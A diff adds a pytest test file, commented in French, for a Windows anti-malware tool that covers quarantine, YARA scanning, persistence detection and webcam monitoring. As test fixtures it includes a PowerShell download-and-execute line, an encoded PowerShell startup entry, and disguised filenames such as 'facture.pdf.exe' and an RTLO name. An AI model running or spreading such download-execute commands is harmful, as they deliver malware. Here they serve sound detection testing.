@@ -1,0 +1,194 @@
+import io
+import zipfile
+from pathlib import Path
+
+import pytest
+
+from saintlambert import alerts, config, persistence, quarantine, updater
+from saintlambert.analyzer import Analyzer
+from saintlambert.heuristics import check_header, check_name
+from saintlambert.yara_engine import YaraEngine
+from saintlambert.paths import BUILTIN_RULES_DIR
+
+
+# ---------------------------------------------------------------- quarantaine
+def test_quarantine_roundtrip(tmp_path):
+    f = tmp_path / "facture.pdf.exe"
+    data = b"MZ" + bytes(range(256)) * 5000
+    f.write_bytes(data)
+    item = quarantine.quarantine_file(f, "test")
+    assert not f.exists()
+    stored = (quarantine.QUAR_DIR / f"{item.id}.slq").read_bytes()
+    assert stored != data and len(stored) == len(data)          # brouillé, même taille
+    assert item.id in {i.id for i in quarantine.list_items()}
+    f.write_bytes(b"autre")                                       # un fichier occupe déjà la place
+    dest = quarantine.restore(item.id)
+    assert dest.name == "facture.pdf (restauré 1).exe"
+    assert dest.read_bytes() == data
+    assert quarantine.get(item.id) is None
+
+
+def test_quarantine_missing_file(tmp_path):
+    with pytest.raises(FileNotFoundError):
+        quarantine.quarantine_file(tmp_path / "absent.exe", "test")
+
+
+# ---------------------------------------------------------------- heuristiques
+def test_heuristics(tmp_path):
+    assert check_name(Path("facture.pdf.exe"))
+    assert check_name(Path("photo\u202egnp.exe"))
+    assert not check_name(Path("setup.exe"))
+    fake = tmp_path / "photo.jpg"
+    fake.write_bytes(b"MZ\x90\x00")
+    assert check_header(fake)
+    real = tmp_path / "vrai.jpg"
+    real.write_bytes(b"\xff\xd8\xff\xe0")
+    assert not check_header(real)
+
+
+# ---------------------------------------------------------------- YARA
+def test_builtin_rules(tmp_path):
+    eng = YaraEngine([BUILTIN_RULES_DIR])
+    assert eng.available, eng.error
+    s = tmp_path / "s.ps1"
+    s.write_text('$c=New-Object Net.WebClient; IEX $c.DownloadString("http://x")')
+    assert any(h.rule == "PowerShell_Download_Execute" for h in eng.scan(s))
+
+
+def test_community_score_filter(tmp_path):
+    d = tmp_path / "community"
+    d.mkdir()
+    (d / "c.yar").write_text(
+        'rule Faible { meta: score = 40 strings: $a = "MARQUEUR" condition: $a }\n'
+        'rule Forte { meta: score = 90 description = "forte" strings: $a = "MARQUEUR" condition: $a }\n')
+    f = tmp_path / "x.txt"
+    f.write_text("MARQUEUR")
+    hits = YaraEngine([d], min_score=60).scan(f)
+    assert [h.rule for h in hits] == ["Forte"] and hits[0].severity == "élevée"
+
+
+# ---------------------------------------------------------------- alertes
+def test_alerts_dedupe():
+    alerts.clear()
+    assert alerts.add("file", "t", "m", "abc", {"path": "x"})
+    assert not alerts.add("file", "t", "m", "abc", {"path": "x"})
+    assert alerts.count() == 1
+    a = alerts.pending()[0]
+    alerts.resolve(a["id"])
+    assert alerts.count() == 0
+
+
+# ---------------------------------------------------------------- démarrage
+def _e(key, cat, cmd, name="x"):
+    return persistence.Entry(key, cat, name, cmd, "loc")
+
+
+def test_persistence_detection(monkeypatch):
+    persistence.BASELINE_FILE.unlink(missing_ok=True)
+    current = [_e("run|a", "run", "a.exe"), _e("service|svc", "service", r"C:\Windows\system32\svchost.exe -k x")]
+    monkeypatch.setattr(persistence, "collect", lambda include_slow=True: list(current))
+    found, created = persistence.check()
+    assert created and found == []                                        # premier passage : référence
+    current += [_e("run|b", "run", "powershell -enc AAA"),                  # nouvel ajout -> signalé
+                _e("service|win", "service", r"C:\Windows\system32\new.exe"),  # service Windows -> silencieux
+                _e("task|\\t", "task", "t.exe")]
+    current[0] = _e("run|a", "run", "a-modifie.exe")                       # Run modifié -> signalé
+    found, created = persistence.check()
+    keys = sorted(e.key for e in found)
+    assert keys == ["run|a", "run|b", "task|\\t"]
+    persistence.allow(next(e for e in found if e.key == "run|b"))
+    found, _ = persistence.check()
+    assert "run|b" not in {e.key for e in found}
+
+
+def test_trusted_location():
+    assert _e("service|s", "service", r'"C:\Windows\System32\svchost.exe" -k').trusted_location
+    assert not _e("service|s", "service", r"C:\Users\x\AppData\evil.exe").trusted_location
+    assert not _e("run|r", "run", r"C:\Windows\System32\rundll32.exe evil.dll").trusted_location
+
+
+# ---------------------------------------------------------------- mises à jour
+def test_version_compare():
+    assert updater.version_tuple("v1.10.0") > updater.version_tuple("1.9.9")
+    assert updater.version_tuple("1.2.0") == updater.version_tuple("1.2")[:2] + (0,)
+
+
+def test_install_rules(tmp_path):
+    with pytest.raises(RuntimeError):
+        updater.install_rules(b"rule cassee { condition: }", "v0")
+    assert not updater.RULES_FILE.exists()
+    good = b'rule A { meta: score = 70 strings: $a = "A1" condition: $a }\nrule B { condition: false }'
+    buf = io.BytesIO()
+    with zipfile.ZipFile(buf, "w") as z:
+        z.writestr("packages/core/yara-rules-core.yar", good)
+        z.writestr("LICENSE.txt", "x")
+    assert updater.install_rules(updater._extract_rules(buf.getvalue()), "v-test") == 2
+    assert updater.rules_info()["version"] == "v-test" and not updater.rules_due()
+
+
+# ---------------------------------------------------------------- analyseur et configuration
+def test_allowlist(tmp_path):
+    f = tmp_path / "doc.pdf"
+    f.write_bytes(b"MZ\x90\x00programme")
+    cfg = dict(config.load(), malwarebazaar_enabled=False, community_rules=False)
+    rep = Analyzer(cfg).analyze_file(f)
+    assert rep.verdict == "malveillant"
+    cfg["allowlist_sha256"] = [rep.sha256]
+    assert Analyzer(cfg).analyze_file(f).verdict == "propre"
+
+
+def test_config_update():
+    config.update(lambda c: c.__setitem__("notify_clean", True))
+    assert config.load()["notify_clean"] is True
+    config.update(lambda c: c.__setitem__("notify_clean", False))
+
+
+def test_windows_noise_is_trusted(monkeypatch):
+    sid = r"\SoftLanding\S-1-5-21-1-2-3-1001" + "\\"
+    soft = persistence.Entry(r"task|\softlanding\s-1-5-21\softlandingdeferraltask-{d7aa8c95-9b08-453f-937d-4e292f9e8c1c}",
+                             "task", "SoftLandingDeferralTask-{d7aa8c95-9b08-453f-937d-4e292f9e8c1c}",
+                             "COM {AF28889E-B0FD-494C-9FB0-D3B058A96B34}", sid, "machine")
+    assert soft.trusted_location
+    fake = persistence.Entry(r"task|\softlanding\x", "task", "x", r"C:\Users\x\evil.exe", sid, "machine")
+    assert not fake.trusted_location                                   # un vrai programme n'est pas couvert
+    edge = persistence.Entry("run|hklm\\...\\runonce|msedge_cleanup_{f3017226-fe2a-4295-8bdf-00c3a9a7e4c5}", "run",
+                             "msedge_cleanup_{F3017226-FE2A-4295-8BDF-00C3A9A7E4C5}",
+                             r'"C:\Program Files (x86)\Microsoft\EdgeWebView\Application\159.0\Installer\setup.exe" --x',
+                             r"HKLM\Software\Microsoft\Windows\CurrentVersion\RunOnce", "machine")
+    assert edge.trusted_location
+
+
+def test_guid_rotation_not_new(monkeypatch):
+    persistence.BASELINE_FILE.unlink(missing_ok=True)
+    g1, g2 = "{11111111-2222-3333-4444-555555555555}", "{aaaaaaaa-bbbb-cccc-dddd-eeeeeeeeeeee}"
+    state = {"g": g1}
+    monkeypatch.setattr(persistence, "collect", lambda include_slow=True: [
+        persistence.Entry(f"task|\\vendor\\updatetask-{state['g']}", "task", f"UpdateTask-{state['g']}", "u.exe", "\\vendor\\")])
+    assert persistence.check() == ([], True)
+    state["g"] = g2                                                    # même tâche, nouvel identifiant
+    assert persistence.check() == ([], False)
+
+
+# ---------------------------------------------------------------- caméra et micro
+def test_privacy_watcher():
+    from saintlambert import privacy
+    U = privacy.Usage
+    state = {"u": [U("webcam", r"C:\Apps\zoom.exe", True, 1000, 1100, False)]}
+    w = privacy.Watcher(reader=lambda: list(state["u"]))
+    assert w.poll() == []                                              # rien d'allumé au démarrage
+    state["u"] = [U("webcam", r"C:\Apps\zoom.exe", True, 2000, 0, True),
+                  U("microphone", "MicrosoftTeams_8wekyb3d8bbwe", False, 2500, 0, True)]
+    started = w.poll()
+    assert sorted(u.name for u in started) == ["MicrosoftTeams", "zoom.exe"]
+    assert w.poll() == []                                              # pas de nouvelle alerte tant que rien ne change
+
+
+def test_privacy_filetime_and_names():
+    from saintlambert import privacy
+    assert privacy._filetime(0) == 0 and privacy._filetime(None) == 0
+    assert abs(privacy._filetime(116444736000000000 + 10_000_000) - 1.0) < 1e-6   # 1 s après 1970
+    seen = {}
+    privacy._add(seen, privacy.Usage("webcam", r"C:\x\cam.exe", True, 50, 0, False))
+    assert seen["webcam|c:\\x\\cam.exe"].in_use
+    privacy._add(seen, privacy.Usage("webcam", "jamais", False, 0, 0, False))
+    assert len(seen) == 1                                              # jamais utilisé : ignoré
